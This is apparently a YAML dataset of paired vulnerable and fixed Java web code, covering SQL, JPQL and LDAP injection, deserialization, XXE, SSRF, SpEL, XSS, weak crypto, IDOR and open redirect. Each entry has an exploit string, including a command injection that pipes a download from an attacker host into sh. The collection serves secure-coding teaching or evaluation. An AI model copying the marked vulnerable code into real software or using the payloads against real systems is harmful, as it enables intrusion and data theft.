@@ -1,0 +1,429 @@
+# Curated vulnerable / fixed pairs - Java (Spring Boot, Servlet API, JDBC, JPA).
+# `// VULN` marks the vulnerable line(s); markers are stripped before the code is used anywhere.
+
+- id: java-jdbc-statement-sqli
+  language: java
+  framework: spring
+  cwe: CWE-89
+  severity: critical
+  title: JDBC Statement with a concatenated request parameter
+  vulnerable: |
+    @GetMapping("/users")
+    public List<User> findUsers(@RequestParam String lastName) throws SQLException {
+        String sql = "SELECT id, first_name, last_name FROM users WHERE last_name = '" + lastName + "'"; // VULN
+        try (Connection conn = dataSource.getConnection();
+             Statement stmt = conn.createStatement();
+             ResultSet rs = stmt.executeQuery(sql)) {
+            return mapUsers(rs);
+        }
+    }
+  fixed: |
+    @GetMapping("/users")
+    public List<User> findUsers(@RequestParam String lastName) throws SQLException {
+        String sql = "SELECT id, first_name, last_name FROM users WHERE last_name = ?";
+        try (Connection conn = dataSource.getConnection();
+             PreparedStatement stmt = conn.prepareStatement(sql)) {
+            stmt.setString(1, lastName);
+            try (ResultSet rs = stmt.executeQuery()) {
+                return mapUsers(rs);
+            }
+        }
+    }
+  explanation: >-
+    Concatenating the parameter into the SQL text lets a quote break out of the literal and inject SQL.
+  exploit: >-
+    GET /users?lastName=x' OR '1'='1
+  fix: >-
+    Use PreparedStatement placeholders and setString / setInt for every value.
+
+- id: java-jpql-concat
+  language: java
+  framework: jpa
+  cwe: CWE-89
+  severity: high
+  title: JPQL query string concatenated with user input
+  vulnerable: |
+    public List<Product> search(String name) {
+        return entityManager
+            .createQuery("SELECT p FROM Product p WHERE p.name LIKE '%" + name + "%'", Product.class) // VULN
+            .getResultList();
+    }
+  fixed: |
+    public List<Product> search(String name) {
+        return entityManager
+            .createQuery("SELECT p FROM Product p WHERE p.name LIKE :name", Product.class)
+            .setParameter("name", "%" + name + "%")
+            .getResultList();
+    }
+  explanation: >-
+    JPQL/HQL injection works like SQL injection: the attacker changes the query logic and can read other
+    entities' data.
+  exploit: >-
+    name=x' OR p.price > 0 OR p.name LIKE '
+  fix: >-
+    Use named parameters (setParameter) or the Criteria API.
+
+- id: java-runtime-exec-shell
+  language: java
+  framework: spring
+  cwe: CWE-78
+  severity: critical
+  title: Runtime.exec through sh -c with a request parameter
+  vulnerable: |
+    @PostMapping("/admin/backup")
+    public String backup(@RequestParam String dbName) throws IOException {
+        String cmd = "pg_dump " + dbName + " > /backups/" + dbName + ".sql";
+        Runtime.getRuntime().exec(new String[]{"sh", "-c", cmd}); // VULN
+        return "started";
+    }
+  fixed: |
+    private static final Pattern DB_NAME = Pattern.compile("^[a-z_][a-z0-9_]{0,62}$");
+
+    @PostMapping("/admin/backup")
+    public String backup(@RequestParam String dbName) throws IOException {
+        if (!DB_NAME.matcher(dbName).matches()) {
+            throw new ResponseStatusException(HttpStatus.BAD_REQUEST);
+        }
+        new ProcessBuilder("pg_dump", dbName)
+            .redirectOutput(new File("/backups/" + dbName + ".sql"))
+            .start();
+        return "started";
+    }
+  explanation: >-
+    The parameter becomes part of a shell command line, so ; or $( ) runs arbitrary commands.
+  exploit: >-
+    dbName=shop; curl http://attacker.tld/x | sh;
+  fix: >-
+    Validate with a strict pattern and call ProcessBuilder with separate arguments (no shell).
+
+- id: java-objectinputstream-body
+  language: java
+  framework: spring
+  cwe: CWE-502
+  severity: critical
+  title: Java native deserialization of the request body
+  vulnerable: |
+    @PostMapping("/api/session/restore")
+    public ResponseEntity<String> restore(@RequestBody byte[] body) throws Exception {
+        try (ObjectInputStream in = new ObjectInputStream(new ByteArrayInputStream(body))) {
+            Cart cart = (Cart) in.readObject(); // VULN
+            cartService.save(cart);
+        }
+        return ResponseEntity.ok("restored");
+    }
+  fixed: |
+    @PostMapping("/api/session/restore")
+    public ResponseEntity<String> restore(@RequestBody CartDto body) {
+        cartService.save(body.toCart());
+        return ResponseEntity.ok("restored");
+    }
+  explanation: >-
+    readObject instantiates any serializable class on the classpath; gadget chains (Commons
+    Collections, Spring, etc.) give remote code execution before the cast happens.
+  exploit: >-
+    java -jar ysoserial.jar CommonsCollections6 'id' | curl --data-binary @- /api/session/restore
+  fix: >-
+    Accept JSON bound to a DTO (no polymorphic typing) or apply a strict ObjectInputFilter allow-list.
+
+- id: java-documentbuilder-xxe
+  language: java
+  framework: ""
+  cwe: CWE-611
+  severity: high
+  title: DocumentBuilderFactory with default (DTD-enabled) settings
+  vulnerable: |
+    public Document parse(InputStream xml) throws Exception {
+        DocumentBuilderFactory factory = DocumentBuilderFactory.newInstance(); // VULN
+        DocumentBuilder builder = factory.newDocumentBuilder();
+        return builder.parse(xml);
+    }
+  fixed: |
+    public Document parse(InputStream xml) throws Exception {
+        DocumentBuilderFactory factory = DocumentBuilderFactory.newInstance();
+        factory.setFeature("http://apache.org/xml/features/disallow-doctype-decl", true);
+        factory.setXIncludeAware(false);
+        factory.setExpandEntityReferences(false);
+        return factory.newDocumentBuilder().parse(xml);
+    }
+  explanation: >-
+    JAXP parsers process DTDs by default, so external entities can read files (file://) or perform SSRF.
+  exploit: >-
+    <!DOCTYPE a [<!ENTITY x SYSTEM "file:///etc/passwd">]><a>&x;</a>
+  fix: >-
+    Enable disallow-doctype-decl (or disable external general/parameter entities) on every XML factory.
+
+- id: java-file-traversal
+  language: java
+  framework: spring
+  cwe: CWE-22
+  severity: high
+  title: File download path built from a request parameter
+  vulnerable: |
+    @GetMapping("/files")
+    public ResponseEntity<Resource> download(@RequestParam String name) {
+        File file = new File("/srv/app/files/" + name); // VULN
+        return ResponseEntity.ok(new FileSystemResource(file));
+    }
+  fixed: |
+    private static final Path BASE = Paths.get("/srv/app/files").toAbsolutePath().normalize();
+
+    @GetMapping("/files")
+    public ResponseEntity<Resource> download(@RequestParam String name) {
+        Path target = BASE.resolve(name).normalize();
+        if (!target.startsWith(BASE) || !Files.isRegularFile(target)) {
+            return ResponseEntity.badRequest().build();
+        }
+        return ResponseEntity.ok(new FileSystemResource(target));
+    }
+  explanation: >-
+    ../ sequences in name escape the files directory and allow reading arbitrary server files.
+  exploit: >-
+    GET /files?name=../../../etc/passwd
+  fix: >-
+    Normalize the resolved path and verify it still starts with the base directory.
+
+- id: java-resttemplate-ssrf
+  language: java
+  framework: spring
+  cwe: CWE-918
+  severity: high
+  title: Proxy endpoint forwards to any URL
+  vulnerable: |
+    @GetMapping("/proxy")
+    public String proxy(@RequestParam String url) {
+        return restTemplate.getForObject(url, String.class); // VULN
+    }
+  fixed: |
+    private static final Set<String> ALLOWED_HOSTS = Set.of("api.partner.example.com");
+
+    @GetMapping("/proxy")
+    public String proxy(@RequestParam String url) {
+        URI uri = URI.create(url);
+        if (!"https".equals(uri.getScheme()) || !ALLOWED_HOSTS.contains(uri.getHost())) {
+            throw new ResponseStatusException(HttpStatus.BAD_REQUEST, "host not allowed");
+        }
+        return restTemplate.getForObject(uri, String.class);
+    }
+  explanation: >-
+    The server can be made to call internal services (actuator, metadata endpoints, databases with HTTP
+    interfaces) on the attacker's behalf.
+  exploit: >-
+    /proxy?url=http://localhost:8080/actuator/env
+  fix: >-
+    Validate scheme and host against an allow-list and block internal address ranges.
+
+- id: java-spel-injection
+  language: java
+  framework: spring
+  cwe: CWE-917
+  severity: critical
+  title: SpEL expression evaluated from user input
+  vulnerable: |
+    @GetMapping("/calc")
+    public Object calc(@RequestParam String expr) {
+        ExpressionParser parser = new SpelExpressionParser();
+        return parser.parseExpression(expr).getValue(); // VULN
+    }
+  fixed: |
+    @GetMapping("/calc")
+    public Object calc(@RequestParam String expr) {
+        ExpressionParser parser = new SpelExpressionParser();
+        EvaluationContext context = SimpleEvaluationContext.forReadOnlyDataBinding().build();
+        return parser.parseExpression(expr).getValue(context);
+    }
+  explanation: >-
+    The default StandardEvaluationContext allows type references and method calls, so T(java.lang.Runtime)
+    runs operating-system commands.
+  exploit: >-
+    /calc?expr=T(java.lang.Runtime).getRuntime().exec('id')
+  fix: >-
+    Never evaluate user-supplied expressions; if unavoidable use SimpleEvaluationContext.
+
+- id: java-servlet-reflected-xss
+  language: java
+  framework: servlet
+  cwe: CWE-79
+  severity: medium
+  title: Servlet writes a request parameter into HTML
+  vulnerable: |
+    protected void doGet(HttpServletRequest req, HttpServletResponse resp) throws IOException {
+        String name = req.getParameter("name");
+        resp.setContentType("text/html");
+        resp.getWriter().println("<h1>Welcome, " + name + "</h1>"); // VULN
+    }
+  fixed: |
+    protected void doGet(HttpServletRequest req, HttpServletResponse resp) throws IOException {
+        String name = req.getParameter("name");
+        resp.setContentType("text/html;charset=UTF-8");
+        resp.getWriter().println("<h1>Welcome, " + Encode.forHtml(name) + "</h1>");
+    }
+  explanation: >-
+    The parameter is written to the response without HTML encoding, so injected script runs in the
+    victim's browser.
+  exploit: >-
+    /welcome?name=<script>alert(document.cookie)</script>
+  fix: >-
+    Encode output with the OWASP Java Encoder (Encode.forHtml) or use an auto-escaping template engine.
+
+- id: java-aes-ecb
+  language: java
+  framework: ""
+  cwe: CWE-327
+  severity: medium
+  title: AES used in ECB mode
+  vulnerable: |
+    public byte[] encrypt(byte[] data, SecretKey key) throws GeneralSecurityException {
+        Cipher cipher = Cipher.getInstance("AES/ECB/PKCS5Padding"); // VULN
+        cipher.init(Cipher.ENCRYPT_MODE, key);
+        return cipher.doFinal(data);
+    }
+  fixed: |
+    public byte[] encrypt(byte[] data, SecretKey key) throws GeneralSecurityException {
+        byte[] iv = new byte[12];
+        new SecureRandom().nextBytes(iv);
+        Cipher cipher = Cipher.getInstance("AES/GCM/NoPadding");
+        cipher.init(Cipher.ENCRYPT_MODE, key, new GCMParameterSpec(128, iv));
+        byte[] ct = cipher.doFinal(data);
+        return ByteBuffer.allocate(iv.length + ct.length).put(iv).put(ct).array();
+    }
+  explanation: >-
+    ECB encrypts identical blocks to identical ciphertext and has no integrity, leaking patterns and
+    allowing block cut-and-paste attacks.
+  exploit: >-
+    Swap or replay 16-byte ciphertext blocks (e.g. the role field of an encrypted token).
+  fix: >-
+    Use an authenticated mode such as AES-GCM with a random IV per message.
+
+- id: java-random-reset-token
+  language: java
+  framework: ""
+  cwe: CWE-338
+  severity: high
+  title: java.util.Random used for password-reset tokens
+  vulnerable: |
+    public String generateResetToken() {
+        Random random = new Random(); // VULN
+        return Long.toHexString(random.nextLong()) + Long.toHexString(random.nextLong());
+    }
+  fixed: |
+    private static final SecureRandom RNG = new SecureRandom();
+
+    public String generateResetToken() {
+        byte[] bytes = new byte[32];
+        RNG.nextBytes(bytes);
+        return Base64.getUrlEncoder().withoutPadding().encodeToString(bytes);
+    }
+  explanation: >-
+    java.util.Random is a 48-bit LCG; one observed output reveals the state and all following tokens.
+  exploit: >-
+    Request a reset for your own account, recover the seed from the token and predict the next token.
+  fix: >-
+    Use SecureRandom with at least 128 bits of entropy.
+
+- id: java-trust-all-certificates
+  language: java
+  framework: ""
+  cwe: CWE-295
+  severity: high
+  title: TrustManager that accepts every certificate
+  vulnerable: |
+    TrustManager[] trustAll = new TrustManager[]{ new X509TrustManager() { // VULN
+        public void checkClientTrusted(X509Certificate[] chain, String authType) {}
+        public void checkServerTrusted(X509Certificate[] chain, String authType) {}
+        public X509Certificate[] getAcceptedIssuers() { return new X509Certificate[0]; }
+    }};
+    SSLContext ctx = SSLContext.getInstance("TLS");
+    ctx.init(null, trustAll, new SecureRandom());
+    HttpsURLConnection.setDefaultSSLSocketFactory(ctx.getSocketFactory());
+  fixed: |
+    KeyStore trustStore = KeyStore.getInstance("PKCS12");
+    try (InputStream in = Files.newInputStream(Path.of("/etc/app/internal-ca.p12"))) {
+        trustStore.load(in, trustStorePassword);
+    }
+    TrustManagerFactory tmf = TrustManagerFactory.getInstance(TrustManagerFactory.getDefaultAlgorithm());
+    tmf.init(trustStore);
+    SSLContext ctx = SSLContext.getInstance("TLS");
+    ctx.init(null, tmf.getTrustManagers(), new SecureRandom());
+  explanation: >-
+    Empty checkServerTrusted disables certificate validation for all HTTPS connections, enabling
+    man-in-the-middle attacks on credentials and API traffic.
+  exploit: >-
+    Intercept the traffic with mitmproxy using a self-signed certificate.
+  fix: >-
+    Keep default validation; trust a private CA through a TrustManagerFactory instead.
+
+- id: java-ldap-filter-injection
+  language: java
+  framework: ""
+  cwe: CWE-90
+  severity: high
+  title: LDAP search filter concatenated with the user name
+  vulnerable: |
+    public boolean userExists(String username) throws NamingException {
+        String filter = "(&(objectClass=person)(uid=" + username + "))"; // VULN
+        NamingEnumeration<SearchResult> results = ctx.search("ou=people,dc=example,dc=com", filter, controls);
+        return results.hasMore();
+    }
+  fixed: |
+    public boolean userExists(String username) throws NamingException {
+        String filter = "(&(objectClass=person)(uid={0}))";
+        NamingEnumeration<SearchResult> results =
+            ctx.search("ou=people,dc=example,dc=com", filter, new Object[]{username}, controls);
+        return results.hasMore();
+    }
+  explanation: >-
+    Filter metacharacters such as * ( ) & | change the LDAP query, enabling authentication bypass or
+    directory enumeration.
+  exploit: >-
+    username=*)(uid=*))(|(uid=*
+  fix: >-
+    Use the filter-argument form of DirContext.search ({0}) or escape with an LDAP encoder.
+
+- id: java-spring-idor
+  language: java
+  framework: spring
+  cwe: CWE-639
+  severity: high
+  title: Account loaded by path id without an ownership check
+  vulnerable: |
+    @GetMapping("/api/accounts/{id}")
+    public Account getAccount(@PathVariable Long id, Principal principal) {
+        return accountRepository.findById(id).orElseThrow(NotFoundException::new); // VULN
+    }
+  fixed: |
+    @GetMapping("/api/accounts/{id}")
+    public Account getAccount(@PathVariable Long id, Principal principal) {
+        return accountRepository.findByIdAndOwnerUsername(id, principal.getName())
+            .orElseThrow(NotFoundException::new);
+    }
+  explanation: >-
+    The principal is available but never used, so every authenticated user can read every account.
+  exploit: >-
+    GET /api/accounts/1001, /api/accounts/1002, ...
+  fix: >-
+    Scope the lookup to the authenticated principal or enforce it with @PostAuthorize / a policy check.
+
+- id: java-redirect-prefix
+  language: java
+  framework: spring
+  cwe: CWE-601
+  severity: medium
+  title: Spring MVC redirect to a request parameter
+  vulnerable: |
+    @GetMapping("/sso/callback")
+    public String callback(@RequestParam String returnUrl) {
+        return "redirect:" + returnUrl; // VULN
+    }
+  fixed: |
+    @GetMapping("/sso/callback")
+    public String callback(@RequestParam String returnUrl) {
+        boolean local = returnUrl.startsWith("/") && !returnUrl.startsWith("//") && !returnUrl.contains("\\");
+        return "redirect:" + (local ? returnUrl : "/");
+    }
+  explanation: >-
+    Any absolute URL is accepted after SSO, so attackers can bounce victims to phishing pages through a
+    trusted domain.
+  exploit: >-
+    /sso/callback?returnUrl=https://evil.tld
+  fix: >-
+    Accept only relative paths or hosts from an allow-list.
